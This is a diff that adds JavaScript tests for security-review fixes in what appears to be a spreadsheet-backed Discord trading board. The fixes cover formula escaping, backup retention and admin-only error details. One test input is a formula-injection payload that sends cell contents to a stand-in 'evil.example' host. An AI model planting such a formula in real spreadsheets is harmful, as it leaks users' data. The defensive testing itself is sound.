@@ -922,3 +922,60 @@ test('maintenance: if the backup fails, maintenance is NOT left on and the Admin
   w.book.insertSheet = real;
   assert.equal(mcall(w, { action: 'maintset', on: true }).maint.on, true);
 });
+
+// ---- security review (C4) fixes ------------------------------------------------------------------
+test('C4: a Discord name that looks like a formula is stored as text (Trade Board, paste, Manual AGMs, restore)', () => {
+  const w = world();
+  const evil = '=IMAGE("https://evil.example/x?"&A1)';
+  assert.ok(!addPost(w, { postedBy: evil }).postError);
+  assert.equal(rows(w)[0][7], "'" + evil);
+  const pasted = JSON.parse(w.api.savePost_(Object.assign({ action: 'paste', gm: 'Alpha', postedBy: '+cmd', entries: [{ type: 'LTF', tier: 'Master', round: 1, pick: '', toRound: '', toPick: '' }] }, GM1)));
+  assert.ok(!pasted.postError, pasted.postError);
+  assert.ok(rows(w).some((r) => r[7] === "'+cmd"));
+  agmCall(w, { action: 'agmadd', agmId: ID1, franchise: 'Art Club' }, { discordId: '444', roles: [ADMIN], postedBy: '@admin' });
+  assert.equal(w.book.getSheetByName('Manual AGMs').cells[1][2], "'@admin");
+  const snap = mcall(w, { action: 'backupnow' }).backups[0].name;
+  w.book.getSheetByName(snap).cells[1][1] = '=HYPERLINK("x")';   // a hand-edited backup
+  mcall(w, { action: 'maintset', on: true });
+  assert.ok(!mcall(w, { action: 'restore', name: snap }).postError);
+  assert.ok(rows(w).some((r) => r[0] === "'=HYPERLINK(\"x\")"));
+  assert.match(addPost(w, { postedBy: 'x' }).postError, /in maintenance/);   // still in maintenance after the restore
+});
+
+test('C4: a normal name is stored unchanged', () => {
+  const w = world();
+  addPost(w, { postedBy: 'w.ntr' });
+  assert.equal(rows(w)[0][7], 'w.ntr');
+});
+
+test('C4: "Run anyway" takes a backup first; a normal cleanup does not', () => {
+  const w = world();
+  mcall(w, { action: 'prunerun' });
+  assert.equal(mcall(w, { action: 'adminstate' }).backups.length, 0);
+  mcall(w, { action: 'prunerun', force: true });
+  assert.deepEqual(mcall(w, { action: 'adminstate' }).backups.map((b) => b.reason), ['Before cleanup (run anyway)']);
+});
+
+test('C4: the newest "Maintenance switched on" backup is never rotated out', () => {
+  const w = world();
+  mcall(w, { action: 'maintset', on: true });
+  mcall(w, { action: 'maintset', on: false });
+  for (let i = 0; i < 7; i++) mcall(w, { action: 'backupnow' });
+  const b = mcall(w, { action: 'adminstate' }).backups;
+  assert.equal(b.length, 6);                                             // the newest 5, plus the kept restore point
+  assert.equal(b.filter((x) => x.reason === 'Maintenance switched on').length, 1);
+  mcall(w, { action: 'maintset', on: true });                            // a newer one: the old one may now go
+  for (let i = 0; i < 5; i++) mcall(w, { action: 'backupnow' });
+  const b2 = mcall(w, { action: 'adminstate' }).backups;
+  assert.equal(b2.filter((x) => x.reason === 'Maintenance switched on').length, 1);
+  assert.equal(b2.length, 6);
+});
+
+test('C4: error details from the maintenance actions go to Admins only', () => {
+  const w = world();
+  Object.defineProperty(w.props, 'MAINT', { get() { throw new Error('internal detail 123'); }, configurable: true, enumerable: true });
+  const non = mcall(w, { action: 'maint' }, { discordId: '111', roles: [] });
+  assert.match(non.postError, /^Could not read or write the sheet right now\.$/);
+  const adm = mcall(w, { action: 'maint' });
+  assert.match(adm.postError, /internal detail 123/);
+});
